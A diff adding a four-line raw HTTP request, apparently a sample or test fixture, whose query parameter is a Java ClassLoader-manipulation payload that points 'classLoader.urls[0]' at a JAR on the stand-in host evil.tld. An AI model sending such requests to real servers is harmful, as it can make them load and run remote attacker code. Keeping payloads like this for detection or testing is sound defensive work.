@@ -1,0 +1,4 @@
+GET /a?id="class.classLoader.urls[0]%3Dhttp://evil.tld/x.jar" HTTP/1.1
+Host: demo.example.com
+Connection: close
+
